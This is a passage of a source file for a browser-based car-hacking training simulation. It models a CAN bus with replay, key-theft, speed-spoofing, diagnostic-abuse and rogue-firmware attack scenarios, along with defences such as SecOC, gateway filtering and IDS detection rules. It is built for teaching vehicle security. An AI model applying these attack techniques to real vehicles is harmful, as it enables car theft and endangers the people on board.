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" alt="DCG Coimbatore logo"><div><h1>Vehicle Security Lab</h1><p>DCG Coimbatore Meetup 2026 · hack the car, then defend it</p></div></div>
+ <div class="seg" role="group" aria-label="Mode"><button id="mGuided" aria-pressed="true">Guided demo</button><button id="mFree" aria-pressed="false">Free play</button></div>
+ <div class="row"><span class="mut sm">Vehicle time</span><span class="clock" id="clock">01:58:00</span><button class="b sm" id="presBtn" aria-pressed="false">Presenter mode</button><button class="b sm" id="zOut" aria-label="Make everything smaller">A−</button><button class="b sm" id="zIn" aria-label="Make everything bigger">A+</button><button class="b sm" id="demoReset" title="Fresh car; keeps your capture and defences">Demo reset</button><button class="b sm" id="resetAll">Reset lab</button></div>
+</header>
+
+<div class="wrap">
+ <section class="tour on" id="tour" aria-live="polite">
+  <div class="n" id="tN">1</div>
+  <div><h2 id="tT"></h2><p id="tD"></p><div class="sm done" id="tDone"></div></div>
+  <div class="row"><button class="b sm" id="tBack">Back</button><button class="b pri" id="tNext">Next</button></div>
+ </section>
+
+ <div class="grid">
+  <!-- column 1: car -->
+  <div class="c1" style="display:flex;flex-direction:column;gap:14px">
+   <section class="card" id="carCard">
+    <div class="hd"><h2>The car</h2><span class="pill p-mute" id="carSum">Parked · locked</span></div>
+    <div class="carfig" id="carFig"></div>
+    <div class="cluster">
+     <div class="gauge" id="gauge"></div>
+     <div class="lamps" id="lamps"></div>
+    </div>
+    <h3>Owner controls</h3>
+    <div class="ctrl">
+     <button class="b" id="fobUnlock">Unlock (key fob)</button><button class="b" id="fobLock">Lock (key fob)</button><button class="b" id="engBtn">Start engine</button>
+     <button class="b" id="leftBtn">◀ Indicator</button><button class="b" id="rightBtn">Indicator ▶</button><button class="b" id="hazBtn">Hazards</button>
+    </div>
+    <label class="f">Target speed <span><b id="spdV">0</b> km/h</span><input type="range" id="spd" min="0" max="120" step="5" value="0" aria-label="Target speed"></label>
+    <label class="f">Where is the key fob?<select id="fobLoc"><option value="car">With the owner, at the car</option><option value="house">In the house, 30 m away</option></select></label>
+   </section>
+   <section class="card" id="defCard">
+    <div class="hd"><h2>Defences</h2><span class="pill p-mute" id="defSum">0 of 6 on</span></div>
+    <div id="defs"></div>
+    <div class="row"><button class="b sm" id="allOn">All on</button><button class="b sm" id="allOff">All off</button></div>
+   </section>
+  </div>
+
+  <!-- column 2: CAN bus -->
+  <section class="card c2" id="busCard">
+   <div class="hd"><h2>CAN bus · body and powertrain</h2><span class="pill p-mute" id="busRate">0 frames/s</span></div>
+   <div class="row">
+    <button class="b pri" id="capBtn">Start capture</button>
+    <button class="b" id="baseBtn" disabled>Mark baseline</button>
+    <button class="b" id="dlLog">Download .log</button>
+    <label class="row sm mut"><input type="checkbox" id="teach" checked> Teacher view (show sender and meaning)</label>
+   </div>
+   <div class="tabs" role="tablist"><button role="tab" aria-selected="true" data-bt="sniff">Sniffer (by ID)</button><button role="tab" aria-selected="false" data-bt="dump">Live dump</button></div>
+   <div id="snPane"><div class="row sm mut" style="margin-bottom:6px"><label class="row"><input type="checkbox" id="onlyCh"> Only new or changed since baseline</label></div><div class="snwrap" id="sniffer"></div></div>
+   <div id="dumpPane" hidden><div class="dump" id="dump"></div></div>
+   <p class="sm mut" id="capInfo">Capture is off. Like <span class="mono">candump can0</span> on a CAN adapter plugged into the OBD-II port.</p>
+  </section>
+
+  <!-- column 3: attacker -->
+  <section class="card c3" id="atkCard">
+   <div class="hd"><h2>Attacker console</h2><button class="b sm" id="runAll">Run all attacks</button></div>
+   <div class="alist" id="alist"></div>
+   <div id="adet"></div>
+   <div class="term" id="term" aria-live="polite"></div>
+   <div id="verdict"></div>
+  </section>
+ </div>
+
+ <section class="card lower" id="lower">
+  <div class="tabs" role="tablist"><button role="tab" aria-selected="true" data-lt="soc">Vehicle SOC</button><button role="tab" aria-selected="false" data-lt="dfir" id="dfirTab">DFIR</button><button role="tab" aria-selected="false" data-lt="mx">Attack vs defence</button><button role="tab" aria-selected="false" data-lt="log">Event log</button></div>
+  <div id="lowerBody"></div>
+ </section>
+ <p class="foot">Training simulation. CAN IDs follow the open-source ICSim instrument-cluster simulator where possible; fault codes and the car are illustrative. Only test vehicles you own or are authorised to test.</p>
+</div>
+
+<script>
+{
+"use strict";
+const $=s=>document.querySelector(s);
+const esc=s=>String(s??"").replace(/[&<>"']/g,c=>({"&":"&amp;","<":"&lt;",">":"&gt;",'"':"&quot;","'":"&#39;"}[c]));
+const sleep=ms=>new Promise(r=>setTimeout(r,ms));
+const hx=(n,w=3)=>n.toString(16).toUpperCase().padStart(w,"0");
+const hb=b=>b.toString(16).toUpperCase().padStart(2,"0");
+const hexs=a=>[...a].map(hb).join("");
+
+/* ---------- SHA-256 and HMAC (synchronous, for SecOC MACs) ---------- */
+const K=new Uint32Array([0x428a2f98,0x71374491,0xb5c0fbcf,0xe9b5dba5,0x3956c25b,0x59f111f1,0x923f82a4,0xab1c5ed5,0xd807aa98,0x12835b01,0x243185be,0x550c7dc3,0x72be5d74,0x80deb1fe,0x9bdc06a7,0xc19bf174,0xe49b69c1,0xefbe4786,0x0fc19dc6,0x240ca1cc,0x2de92c6f,0x4a7484aa,0x5cb0a9dc,0x76f988da,0x983e5152,0xa831c66d,0xb00327c8,0xbf597fc7,0xc6e00bf3,0xd5a79147,0x06ca6351,0x14292967,0x27b70a85,0x2e1b2138,0x4d2c6dfc,0x53380d13,0x650a7354,0x766a0abb,0x81c2c92e,0x92722c85,0xa2bfe8a1,0xa81a664b,0xc24b8b70,0xc76c51a3,0xd192e819,0xd6990624,0xf40e3585,0x106aa070,0x19a4c116,0x1e376c08,0x2748774c,0x34b0bcb5,0x391c0cb3,0x4ed8aa4a,0x5b9cca4f,0x682e6ff3,0x748f82ee,0x78a5636f,0x84c87814,0x8cc70208,0x90befffa,0xa4506ceb,0xbef9a3f7,0xc67178f2]);
+function sha256(msg){const l=msg.length,n=((l+9+63)>>6)<<6,b=new Uint8Array(n);b.set(msg);b[l]=0x80;const bits=l*8;b[n-4]=bits>>>24;b[n-3]=bits>>>16&255;b[n-2]=bits>>>8&255;b[n-1]=bits&255;
+ const H=new Uint32Array([0x6a09e667,0xbb67ae85,0x3c6ef372,0xa54ff53a,0x510e527f,0x9b05688c,0x1f83d9ab,0x5be0cd19]),W=new Uint32Array(64),r=(x,k)=>(x>>>k)|(x<<(32-k));
+ for(let o=0;o<n;o+=64){for(let i=0;i<16;i++)W[i]=(b[o+i*4]<<24)|(b[o+i*4+1]<<16)|(b[o+i*4+2]<<8)|b[o+i*4+3];
+  for(let i=16;i<64;i++){const s0=r(W[i-15],7)^r(W[i-15],18)^(W[i-15]>>>3),s1=r(W[i-2],17)^r(W[i-2],19)^(W[i-2]>>>10);W[i]=(W[i-16]+s0+W[i-7]+s1)|0;}
+  let [a,c,d,e,f,g,h,k]=H;
+  for(let i=0;i<64;i++){const S1=r(f,6)^r(f,11)^r(f,25),ch=(f&g)^(~f&h),t1=(k+S1+ch+K[i]+W[i])|0,S0=r(a,2)^r(a,13)^r(a,22),mj=(a&c)^(a&d)^(c&d),t2=(S0+mj)|0;k=h;h=g;g=f;f=(e+t1)|0;e=d;d=c;c=a;a=(t1+t2)|0;}
+  H[0]+=a;H[1]+=c;H[2]+=d;H[3]+=e;H[4]+=f;H[5]+=g;H[6]+=h;H[7]+=k;}
+ const out=new Uint8Array(32);for(let i=0;i<8;i++){out[i*4]=H[i]>>>24;out[i*4+1]=H[i]>>>16&255;out[i*4+2]=H[i]>>>8&255;out[i*4+3]=H[i]&255;}return out;}
+function hmac(key,msg){const k=new Uint8Array(64);k.set(key.length>64?sha256(key):key);const ip=new Uint8Array(64+msg.length),op=new Uint8Array(96);
+ for(let i=0;i<64;i++){ip[i]=k[i]^0x36;op[i]=k[i]^0x5c;}ip.set(msg,64);op.set(sha256(ip),64);return sha256(op);}
+const enc=new TextEncoder();
+const shaHex=s=>hexs(sha256(typeof s==="string"?enc.encode(s):s)).toLowerCase();
+const short=h=>h.slice(0,10)+"…"+h.slice(-4);
+
+/* ---------- clock ---------- */
+const BASE=Date.UTC(2026,11,12,1,58,0);let T0=performance.now();
+const now=()=>performance.now()-T0;
+const clk=(ms=now())=>new Date(BASE+ms).toISOString().slice(11,19);
+const ts=ms=>((BASE+ms)/1000).toFixed(6);
+
+/* ---------- network database (ICSim-style IDs where possible) ---------- */
+const DBC={0x0D0:{n:"Engine RPM",ecu:"ECM",p:100,cnt:[0]},0x130:{n:"Steering angle",ecu:"EPS",p:100,cnt:[0]},0x188:{n:"Turn signals",ecu:"BCM",p:200,cnt:[]},
+ 0x19B:{n:"Door lock command",ecu:"BCM",p:0,cnt:[],prot:1},0x1A0:{n:"Brake assist enable",ecu:"ESC",p:200,cnt:[1],prot:1},0x244:{n:"Vehicle speed",ecu:"ECM",p:100,cnt:[0],prot:1},
+ 0x2A0:{n:"Smart key status",ecu:"Key ECU",p:500,cnt:[2],prot:1},0x2B0:{n:"Immobiliser status",ecu:"ECM",p:500,cnt:[1]},0x320:{n:"BCM heartbeat",ecu:"BCM",p:500,cnt:[0]},
+ 0x412:{n:"Odometer",ecu:"Cluster",p:1000,cnt:[0]},0x7E0:{n:"UDS request to BCM",ecu:"Tester",p:0,cnt:[]},0x7E8:{n:"UDS response from BCM",ecu:"BCM",p:0,cnt:[]}};
+const ENTRY={OBD:"OBD-II port",HEAD:"headlight wiring",IVI:"infotainment unit",ECU:"vehicle ECU"};
+const DEFS=[["gw","Central gateway filtering","Only diagnostic messages pass from the OBD port; the infotainment unit can't send chassis or body commands."],
+ ["secoc","SecOC message authentication","Doors, key, speed and brake messages carry a freshness counter and a MAC (HMAC-SHA256, truncated). Forged or replayed frames are dropped."],
+ ["ids","In-vehicle IDS + vehicle SOC","Watches message rates, timing and unknown IDs, and reports anomalies to the SOC. It detects; it does not block."],
+ ["uwb","UWB distance bounding","Keyless entry measures the radio round-trip time, so a key 30 m away can't open the car."],
+ ["uds","Strong diagnostic access","Seed-key uses an HSM secret, and 3 wrong keys lock the ECU out."],
+ ["ota","Signed OTA + secure boot","ECUs install only firmware whose manifest is signed by the OEM (ECDSA P-256)."]];
+const RULES={R1:"Rule 1 · Unlock or key with no key",R2:"Rule 2 · Unknown CAN traffic",R3:"Rule 3 · Diagnostics off-site",R5:"Rule 5 · Firmware mismatch"};
+
+/* ---------- state ---------- */
+let S;const flags={};
+function fresh(){return{def:{gw:false,secoc:false,ids:false,uwb:false,uds:false,ota:false},
+ car:{locked:true,engine:false,immob:true,speed:0,target:0,disp:0,left:false,right:false,haz:false,blink:false,keyValidAt:-1e9,brakeOffUntil:0,contained:false,odo:24817,
+  keys:[{slot:1,label:"Owner key",added:"Factory",via:"End of line"},{slot:2,label:"Spare key",added:"Factory",via:"End of line"}],
+  fw:{ECM:{v:"7.4.2",h:shaHex("ECM-7.4.2")},BCM:{v:"3.1.0",h:shaHex("BCM-3.1.0")},IVI:{v:"5.2.0",h:shaHex("IVI-5.2.0")}},dtcs:[],newKey:false,uwbRefused:0},
+ fob:"car",lastRF:-1e9,lastFobAuth:-1e9,lastBcmCmd:-1e9,why:null,ring:[],cap:{on:false,frames:[],base:null},sniff:{},rate:[],
+ alerts:[],gwlog:[],tl:[],log:[],mx:{},dfir:null,attacker:null,uds:{tries:0,lockUntil:0,unlocked:false},stats:{secocRej:0},ui:{atk:"replay",bt:"sniff",lt:"soc"}};}
+S=fresh();
+const cnt={},fv={},rv={},KEYS={},due={},idsWin={},alertAt={},idsLast={},idsTim={};
+for(const id of Object.keys(DBC)){const k=new Uint8Array(16);crypto.getRandomValues(k);KEYS[id]=k;}
+const OEM={};
+
+/* ---------- logging ---------- */
+function log(who,res,msg){S.log.unshift({t:now(),who,res,msg});if(S.log.length>400)S.log.length=400;if(S.ui.lt==="log")renderLower();}
+function tl(ev,detail,ev2){S.tl.push({t:now(),ev,detail,...(ev2||{})});}
+function dtc(code,txt){if(!S.car.dtcs.some(d=>d.code===code))S.car.dtcs.push({code,txt,t:now()});}
+
+/* ---------- SecOC ---------- */
+function macOf(id,p,f){const m=new Uint8Array(11);m[0]=id>>8;m[1]=id&255;m.set(p.slice(0,5),2);m[7]=f>>>24;m[8]=f>>>16&255;m[9]=f>>>8&255;m[10]=f&255;return hmac(KEYS[id],m);}
+function protect(id,p){const d=new Uint8Array(8);d.set(p.slice(0,5));if(S.def.secoc&&DBC[id]&&DBC[id].prot){fv[id]=(fv[id]||0)+1;d[5]=fv[id]&255;const m=macOf(id,d,fv[id]);d[6]=m[0];d[7]=m[1];}return d;}
+function verify(f){const last=rv[f.id]||0;let c=(last&~255)|f.d[5];if(c<=last)c+=256;if(c-last>64)return{ok:false,why:"freshness counter out of window"};
+ const m=macOf(f.id,f.d,c);if(m[0]!==f.d[6]||m[1]!==f.d[7])return{ok:false,why:(f.d[5]|f.d[6]|f.d[7])===0?"no MAC on the message":"MAC check failed"};rv[f.id]=c;return{ok:true};}
+
+/* ---------- bus ---------- */
+function bus(id,data,src,entry){const f={t:now(),id,d:data,src,entry:entry||"ECU"};
+ S.ring.push(f);if(S.ring.length>4000)S.ring.splice(0,1000);S.rate.push(f.t);
+ if(S.cap.on){S.cap.frames.push(f);if(S.cap.frames.length>6000)S.cap.frames.splice(0,1000);}
+ const s=S.sniff[id]||(S.sniff[id]={id,n:0,d:null,prev:null,ts:[]});s.prev=s.d;s.d=data;s.n++;s.last=f.t;s.lastSrc=src;s.ts.push(f.t);if(s.ts.length>40)s.ts.shift();
+ ids(f);
+ let res={ok:true};
+ if(DBC[id]&&DBC[id].prot&&S.def.secoc){const v=verify(f);if(!v.ok){f.rej=v.why;S.stats.secocRej++;res={ok:false,why:"SecOC: "+v.why,by:"SecOC"};}}
+ if(res.ok)apply(f);
+ return res;}
+function inject(entry,id,data,src){if(S.def.gw&&(entry==="OBD"||entry==="IVI")){const allow=entry==="OBD"?(id===0x7DF||(id>=0x7E0&&id<=0x7EF)):false;
+  if(!allow){S.gwlog.push({t:now(),entry,id});if(S.gwlog.length>300)S.gwlog.shift();if(S.def.ids)raise("R2","Gateway blocked 0x"+hx(id)+" coming from the "+ENTRY[entry],"high","gw"+entry+id,entry==="IVI"?"pivot":null);
+   return{ok:false,why:"Gateway: 0x"+hx(id)+" is not allowed from the "+ENTRY[entry],by:"Gateway"};}}
+ const d=new Uint8Array(8);d.set(data.slice(0,8));return bus(id,d,src||"ATTACKER",entry);}
+
+function apply(f){const c=S.car,d=f.d;
+ if(f.id===0x19B){const un=d[2]===0x0F;if(c.locked===!un)return;c.locked=!un;
+  tl(un?"Doors unlocked":"Doors locked",f.src==="BCM"?(S.why||"BCM command after key-fob authentication"):"Door actuators obeyed a CAN command the BCM never sent (arrived via "+ENTRY[f.entry]+")",{noBcm:f.src!=="BCM",entry:f.entry});S.why=null;}
+ else if(f.id===0x244){c.disp=((d[3]<<8)|d[4])/100;}
+ else if(f.id===0x188&&f.src!=="BCM"){c.fakeInd=d[0]&3;c.fakeIndUntil=f.t+700;if(!c.fuzzT||f.t-c.fuzzT>5000){c.fuzzT=f.t;tl("Indicators changed by an unexpected CAN message","ID 188 frame not sent by the BCM (arrived via "+ENTRY[f.entry]+")",{fuzz:true,entry:f.entry});}}
+ else if(f.id===0x2A0&&d[0]===1){c.keyValidAt=f.t;if(c.immob){c.immob=false;tl("Immobiliser released","Smart key status “valid” received on CAN",{keyMsg:true,rf:f.t-S.lastRF<1500});}}
+ else if(f.id===0x1A0&&d[0]===0){if(c.brakeOffUntil<f.t)tl("Brake assist disabled","Command on CAN ID 0x1A0 from the "+ENTRY[f.entry],{brakeOff:true,entry:f.entry});c.brakeOffUntil=f.t+2500;}}
+
+/* ---------- IDS ---------- */
+function raise(rule,text,sev,key,atk){if(!S.def.ids)return;const t=now();if(alertAt[key]&&t-alertAt[key]<5000)return;alertAt[key]=t;
+ S.alerts.unshift({n:S.alerts.length+1,t,rule,text,sev,atk,status:"open"});log("IDS",sev==="critical"?"fail":"warn",RULES[rule]+": "+text);flags.alert=true;if(S.ui.lt==="soc")renderLower();}
+function ids(f){if(!S.def.ids)return;const t=f.t,d=DBC[f.id];
+ if(!d)raise("R2","Unknown CAN ID 0x"+hx(f.id)+" on the bus","high","u"+f.id,"ota");
+ if(d&&d.p){const lt=idsLast[f.id];idsLast[f.id]=t;if(lt!==undefined&&t-lt<d.p*0.35){const a=idsTim[f.id]||(idsTim[f.id]=[]);a.push(t);while(a.length&&t-a[0]>1000)a.shift();if(a.length>=3)raise("R2","Timing anomaly on 0x"+hx(f.id)+": frames "+Math.round(t-lt)+" ms apart, normal "+d.p+" ms","high","tm"+f.id,f.id===0x244?"stealth":null);}}
+ const w=idsWin[f.id]||(idsWin[f.id]=[]);w.push(t);while(w.length&&t-w[0]>1000)w.shift();
+ const max=d&&d.p?Math.ceil(1000/d.p*2)+3:10;if(w.length>max)raise("R2","Message flood on 0x"+hx(f.id)+": "+w.length+" frames/s, normal "+(d&&d.p?Math.round(1000/d.p):"0–2"),"high","f"+f.id,f.id===0x244?"spoof":f.id===0x2A0?"theft":null);
+ if(f.id===0x2A0&&f.d[0]===1&&t-S.lastRF>1500)raise("R1","“Key valid” on CAN with no key-fob radio exchange","critical","k","theft");
+ if(f.id===0x19B&&t-S.lastBcmCmd>400)raise("R1","Door command on CAN with no key-fob or BCM event","critical","d","replay");
+ if(f.id===0x7E0&&f.d[1]===0x10&&f.d[2]===0x03)raise("R3","Extended diagnostic session opened at "+clk(t)+", vehicle not at a dealer","high","s","uds");
+ if(f.id===0x7E0&&f.d[1]===0x31)raise("R3","Key-programming routine requested over OBD-II","critical","kp","uds");}
+
+/* ---------- legit ECUs ---------- */
+function legit(id){const c=S.car,k=(cnt[id]=((cnt[id]||0)+1)&255);let p=[0,0,0,0,0];
+ if(id===0x0D0){const r=c.engine?800+Math.round(c.speed*28):0;p=[k,r>>8,r&255,0,0];}
+ else if(id===0x130)p=[k,0x7F,0x80,0,0];
+ else if(id===0x188)p=[((c.left||c.haz)&&c.blink?1:0)|((c.right||c.haz)&&c.blink?2:0),0,0,0,0];
+ else if(id===0x1A0)p=[1,k,0,0,0];
+ else if(id===0x244){const s=Math.round(c.speed*100);p=[k,0,0,s>>8,s&255];}
+ else if(id===0x2A0)p=[c.engine?2:0,c.engine?1:0,k,0,0];
+ else if(id===0x2B0)p=[c.immob?0:1,k,0,0,0];
+ else if(id===0x320)p=[k,c.locked?1:0,c.engine?1:0,0,0];
+ else if(id===0x412){const o=Math.round(c.odo);p=[k,o>>16&255,o>>8&255,o&255,0];}
+ bus(id,protect(id,p),DBC[id].ecu,"ECU");}
+function bcmDoor(un){S.lastBcmCmd=now();bus(0x19B,protect(0x19B,[0,0,un?0x0F:0,0,0]),"BCM","ECU");}
+function keyEcuValid(slot){S.lastRF=now();bus(0x2A0,protect(0x2A0,[1,slot,0,0,0]),"Key ECU","ECU");}
+
+let lastBeacon=0,lastAttest=0;
+function tick(){const t=now(),c=S.car;
+ for(const id of Object.keys(DBC)){const d=DBC[id];if(!d.p)continue;if((due[id]||0)<=t){due[id]=t+d.p;if(!(S.dosUntil>t))legit(+id);}}
+ c.blink=Math.floor(t/400)%2===0;
+ const tgt=c.engine?c.target:0;c.speed+=(tgt-c.speed)*0.05;if(Math.abs(tgt-c.speed)<.3)c.speed=tgt;c.odo+=c.speed/3600/20;
+ if(S.car.fw.IVI.bad&&t-lastBeacon>1000){lastBeacon=t;inject("IVI",0x5F0,[0xDE,0xAD,0xBE,0xEF,Math.random()*255|0,0,0,0],"MALWARE");}
+ if(S.def.ids&&t-lastAttest>3000){lastAttest=t;for(const [e,f] of Object.entries(c.fw))if(f.bad)raise("R5",e==="IVI"?"Head unit reports a firmware hash that matches no OEM release":e+" firmware hash unknown","critical","fw"+e,"ota");}
+ while(S.rate.length&&t-S.rate[0]>1000)S.rate.shift();}
+
+/* ---------- owner actions ---------- */
+function fobBtn(un){if(S.fob!=="car"){log("Owner","warn","The key fob is in the house, out of range.");return false;}
+ S.lastRF=now();S.lastFobAuth=now();tl("Key fob authenticated","Button press, rolling code accepted",{fob:"button"});S.why="BCM command after key-fob button press";bcmDoor(un);if(un)flags.ownerUnlocked=true;else flags.ownerLocked=true;render();return true;}
+function engine(how){const c=S.car;
+ if(c.engine){if(c.speed>2){log("Owner","warn","Slow down to 0 before stopping the engine.");return false;}c.engine=false;c.immob=true;c.target=0;$("#spd").value=0;tl("Engine stopped","");render();return true;}
+ if(c.contained){log("Car","fail","Start refused: restart blocked remotely by the SOC.");tl("Start refused","Remote immobilisation by the SOC",{contained:true});render();return false;}
+ if(how==="owner"){if(S.fob!=="car"){log("Car","fail","Key not detected: the fob is in the house.");render();return false;}keyEcuValid(1);}
+ if(how==="newkey"&&c.newKey)keyEcuValid(3);
+ if(c.immob||now()-c.keyValidAt>10000){log("Car","fail","Start refused: key not detected, immobiliser locked.");render();return false;}
+ c.engine=true;tl("Engine started",how==="owner"?"Push-button start with the owner key":how==="newkey"?"Push-button start with key in slot 3":"Push-button start after the immobiliser was released",{start:how});render();return true;}
+
+/* ---------- OEM signing keys for OTA (real ECDSA P-256) ---------- */
+async function initOEM(){OEM.key=await crypto.subtle.generateKey({name:"ECDSA",namedCurve:"P-256"},false,["sign","verify"]);
+ const img=new Uint8Array(65536);for(let i=0;i<img.length;i++)img[i]=(i*2654435761>>>13)&255;OEM.img=img;
+ OEM.man={ecu:"IVI",version:"5.2.1",size:img.length,sha256:shaHex(img)};OEM.sig=new Uint8Array(await crypto.subtle.sign({name:"ECDSA",hash:"SHA-256"},OEM.key.privateKey,enc.encode(JSON.stringify(OEM.man))));}
+
+/* ---------- UDS ---------- */
